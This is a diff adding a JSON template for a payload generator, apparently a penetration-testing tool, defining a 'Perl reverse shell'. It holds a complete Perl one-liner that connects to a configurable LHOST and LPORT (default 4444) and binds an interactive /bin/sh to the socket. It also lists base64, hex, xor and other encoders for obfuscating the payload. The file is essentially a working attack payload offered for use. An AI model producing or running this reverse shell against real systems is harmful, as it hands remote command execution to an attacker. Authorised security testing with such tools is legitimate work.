@@ -1,0 +1,38 @@
+{
+  "id": "revshell.perl",
+  "category": "revshell",
+  "name": "Perl reverse shell",
+  "description": "Socket + connect + exec.",
+  "fields": [
+    {
+      "name": "lhost",
+      "type": "ip",
+      "label": "LHOST",
+      "default": "0.0.0.0"
+    },
+    {
+      "name": "lport",
+      "type": "port",
+      "label": "LPORT",
+      "default": "4444"
+    }
+  ],
+  "template": "perl -e 'use Socket;$i=\"{{lhost}}\";$p={{lport}};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor",
+    "uppercase",
+    "lowercase"
+  ],
+  "escapeContext": "shell",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
